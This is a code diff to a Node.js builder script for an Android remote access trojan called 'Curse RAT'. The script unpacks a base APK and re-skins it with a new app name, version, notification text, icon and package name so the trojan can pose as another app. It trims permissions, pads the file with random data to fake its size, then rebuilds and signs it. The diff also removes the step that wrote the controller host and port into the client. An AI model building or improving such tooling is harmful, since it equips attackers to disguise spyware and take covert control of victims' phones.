@@ -4,7 +4,7 @@ const path = require('path');
 const crypto = require('crypto');
 
 let config = {
-    hosts: "127.0.0.1:7777", // Legacy support
+    hosts: "127.0.0.1:7777", // Legacy support (دیگر استفاده نمی‌شود)
     appName: "Curse RAT",
     appVersion: "1.0",
     packageName: "com.curse.rat",
@@ -30,52 +30,19 @@ const outputDir = 'output';
 
 try {
     console.log("--- Starting Advanced APK Build ---");
-    console.log(`Config: AppName=${config.appName}, Package=${config.packageName}, Hosts=${config.hosts}`);
+    console.log(`Config: AppName=${config.appName}, Package=${config.packageName}`);
 
     if (!fs.existsSync('base.apk')) {
-        throw new Error("base.apk not found!");
+        throw new Error("base.apk not found! Please make sure the build script compiled the client.");
     }
 
-    if (!fs.existsSync(outputDir)) fs.mkdirSync(outputDir);
+    if (!fs.existsSync(outputDir)) fs.mkdirSync(outputDir, { recursive: true });
 
     // 1. Decompile
     console.log("> Decompiling base.apk...");
     execSync(`apktool d base.apk -o ${workDir} -f`);
 
-    // 2. Patch ConnectionManager.smali (Reverted to single HOST/PORT patching)
-    console.log("> Patching ConnectionManager...");
-    const smaliDirsFound = fs.readdirSync(workDir).filter(d => d.startsWith('smali'));
-    let connSmaliPath = null;
-    for (const sDir of smaliDirsFound) {
-        const p = path.join(workDir, sDir, 'com/curse/rat/ConnectionManager.smali');
-        if (fs.existsSync(p)) {
-            connSmaliPath = p;
-            break;
-        }
-    }
-
-    if (connSmaliPath) {
-        let content = fs.readFileSync(connSmaliPath, 'utf8');
-        const hostPort = config.hosts.split(':');
-        const host = hostPort[0];
-        const port = hostPort[1] || "7777";
-        
-        // Patch values in <clinit> (static constructor) since fields are no longer final
-        content = content.replace(/const-string v(\d+), ".*"\s+sput-object v\1, Lcom\/curse\/rat\/ConnectionManager;->HOST:Ljava\/lang\/String;/, (match, reg) => {
-            return `const-string v${reg}, "${host}"\n    sput-object v${reg}, Lcom/curse/rat/ConnectionManager;->HOST:Ljava/lang/String;`;
-        });
-
-        const portHex = "0x" + parseInt(port).toString(16);
-        content = content.replace(/const\/16 v(\d+), .*\s+sput v\1, Lcom\/curse\/rat\/ConnectionManager;->PORT:I/, (match, reg) => {
-            return `const/16 v${reg}, ${portHex}\n    sput v${reg}, Lcom/curse/rat/ConnectionManager;->PORT:I`;
-        });
-        
-        fs.writeFileSync(connSmaliPath, content);
-    } else {
-        console.warn("  ! Warning: ConnectionManager.smali not found.");
-    }
-
-    // 3. Patch strings.xml
+    // 2. Patch strings.xml
     console.log("> Patching strings.xml...");
     const stringsPath = path.join(workDir, 'res/values/strings.xml');
     if (fs.existsSync(stringsPath)) {
@@ -85,18 +52,18 @@ try {
         fs.writeFileSync(stringsPath, content);
     }
 
-    // 3b. Patch apktool.yml for versioning
+    // 3. Patch apktool.yml for versioning
     console.log("> Patching apktool.yml...");
     const apktoolYamlPath = path.join(workDir, 'apktool.yml');
     if (fs.existsSync(apktoolYamlPath)) {
         let content = fs.readFileSync(apktoolYamlPath, 'utf8');
         content = content.replace(/versionName: .*/, `versionName: ${config.appVersion}`);
-        // Increment versionCode if needed, or just keep it 1
         fs.writeFileSync(apktoolYamlPath, content);
     }
 
-    // 3c. Patch MainService.smali for custom notification
+    // 4. Patch MainService.smali for custom notification
     console.log("> Patching MainService.smali for notification...");
+    const smaliDirsFound = fs.readdirSync(workDir).filter(d => d.startsWith('smali'));
     let mainServiceSmaliPath = null;
     for (const sDir of smaliDirsFound) {
         const p = path.join(workDir, sDir, 'com/curse/rat/MainService.smali');
@@ -120,7 +87,7 @@ try {
         fs.writeFileSync(mainServiceSmaliPath, content);
     }
 
-    // 4. Handle Icon replacement
+    // 5. Handle Icon replacement
     if (config.icon) {
         console.log("> Injecting custom icon and removing adaptive icons...");
         const iconData = config.icon.split(';base64,').pop();
@@ -150,7 +117,7 @@ try {
         });
     }
 
-    // 5. Patch Package Name (Enhanced Surgery)
+    // 6. Patch Package Name (Enhanced Surgery)
     const oldPkg = "com.curse.rat";
     if (config.packageName !== oldPkg) {
         console.log(`> Changing Package Name to ${config.packageName}...`);
@@ -163,10 +130,9 @@ try {
         let manifestPath = path.join(workDir, 'AndroidManifest.xml');
         let manifest = fs.readFileSync(manifestPath, 'utf8');
         
-        // Replace package attribute and any occurrences of the old package string
         manifest = manifest.replace(new RegExp(`package="${oldPkg}"`, 'g'), `package="${newPkg}"`);
-        manifest = manifest.replace(new RegExp(`"${oldPkg}`, 'g'), `"${newPkg}`); // For fully qualified names in quotes
-        manifest = manifest.replace(new RegExp(`>${oldPkg}`, 'g'), `>${newPkg}`); // For names between tags
+        manifest = manifest.replace(new RegExp(`"${oldPkg}`, 'g'), `"${newPkg}`); 
+        manifest = manifest.replace(new RegExp(`>${oldPkg}`, 'g'), `>${newPkg}`); 
         
         fs.writeFileSync(manifestPath, manifest);
 
@@ -175,13 +141,11 @@ try {
         const smaliDirs = fs.readdirSync(workDir).filter(d => d.startsWith('smali'));
         smaliDirs.forEach(sDir => {
             const fullPath = path.join(workDir, sDir);
-            // Replace class descriptors (Lcom/curse/rat/...)
             execSync(`grep -rli "L${oldPath}" ${fullPath} | xargs -r sed -i 's|L${oldPath}|L${newPath}|g'`);
-            // Replace dot notation (com.curse.rat)
             execSync(`grep -rli "${oldPkg}" ${fullPath} | xargs -r sed -i 's|${oldPkg}|${newPkg}|g'`);
         });
 
-        // Global replace in XML files (layout, xml, etc.)
+        // Global replace in XML files
         console.log("  - Replacing strings in XML files...");
         const resSubDirs = ['layout', 'xml', 'values', 'menu'];
         resSubDirs.forEach(sub => {
@@ -202,7 +166,6 @@ try {
                 execSync(`cp -r ${oldDirFull}/* ${newDirFull}/ 2>/dev/null || true`);
                 execSync(`rm -rf ${oldDirFull}`);
                 
-                // Clean up empty parent directories
                 let currentDir = path.dirname(oldDirFull);
                 while (currentDir !== rootSmali && currentDir.length > rootSmali.length) {
                     if (fs.existsSync(currentDir) && fs.readdirSync(currentDir).length === 0) {
@@ -216,13 +179,12 @@ try {
         });
     }
 
-    // 6. Patch Permissions in AndroidManifest.xml
+    // 7. Patch Permissions in AndroidManifest.xml
     if (config.permissions !== "ALL") {
         console.log("> Filtering permissions...");
         let manifest = fs.readFileSync(path.join(workDir, 'AndroidManifest.xml'), 'utf8');
         const permRegex = /<uses-permission android:name="android\.permission\.(.*?)" \/>/g;
         const toKeep = Array.isArray(config.permissions) ? config.permissions : [];
-        // Standard essential permissions
         const essentials = [
             "INTERNET", 
             "ACCESS_NETWORK_STATE", 
@@ -240,7 +202,7 @@ try {
         fs.writeFileSync(path.join(workDir, 'AndroidManifest.xml'), manifest);
     }
 
-    // 7. Fake Size Bloating
+    // 8. Fake Size Bloating
     if (config.fakeSize > 0) {
         console.log(`> Bloating APK by ${config.fakeSize} MB with random data...`);
         const paddingDir = path.join(workDir, 'assets/padding');
@@ -248,24 +210,23 @@ try {
         const paddingFile = path.join(paddingDir, 'data.bin');
         const sizeInBytes = config.fakeSize * 1024 * 1024;
         
-        // Use random data to ensure it's not compressed away
         const buffer = crypto.randomBytes(sizeInBytes);
         fs.writeFileSync(paddingFile, buffer);
     }
 
-    // 8. Rebuild
+    // 9. Rebuild
     const patchedApk = path.join(outputDir, 'patched.apk');
     console.log("> Rebuilding APK...");
     execSync(`apktool b ${workDir} -o ${patchedApk}`);
 
-    // 9. Sign
+    // 10. Sign
     console.log("> Signing APK...");
     if (!fs.existsSync('debug.keystore')) {
         execSync(`keytool -genkey -v -keystore debug.keystore -storepass android -alias androiddebugkey -keypass android -keyalg RSA -keysize 2048 -validity 10000 -dname "CN=Android Debug,O=Android,C=US"`);
     }
     execSync(`jarsigner -verbose -sigalg SHA1withRSA -digestalg SHA1 -keystore debug.keystore -storepass android -keypass android ${patchedApk} androiddebugkey`);
 
-    // 10. Zipalign
+    // 11. Zipalign
     const finalApk = path.join(outputDir, 'Curse.apk');
     console.log("> Zipaligning...");
     execSync(`zipalign -v -f 4 ${patchedApk} ${finalApk}`);
